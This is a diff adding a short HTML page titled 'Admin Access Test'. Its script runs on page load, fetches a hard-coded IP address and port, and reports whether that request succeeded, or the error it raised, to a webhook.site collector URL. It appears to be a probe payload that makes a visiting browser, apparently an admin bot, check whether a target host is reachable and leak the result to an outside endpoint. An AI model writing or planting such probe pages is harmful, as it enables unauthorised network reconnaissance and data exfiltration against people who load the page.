@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Admin Access Test</title>
+</head>
+<body>
+  <h1>ADMIN ACCESS TEST</h1>
+
+  <script>
+    const target = "http://70.153.139.28:6712/";
+    const webhook =
+      "https://webhook.site/2307f77b-badb-46f5-80af-e2cc36db2a62";
+
+    fetch(target, { mode: "no-cors" })
+      .then(() => {
+        fetch(webhook + "?probe=target-fetch-resolved");
+      })
+      .catch((err) => {
+        fetch(
+          webhook + "?probe=target-fetch-error&reason=" +
+          encodeURIComponent(err.message)
+        );
+      });
+  </script>
+</body>
+</html>
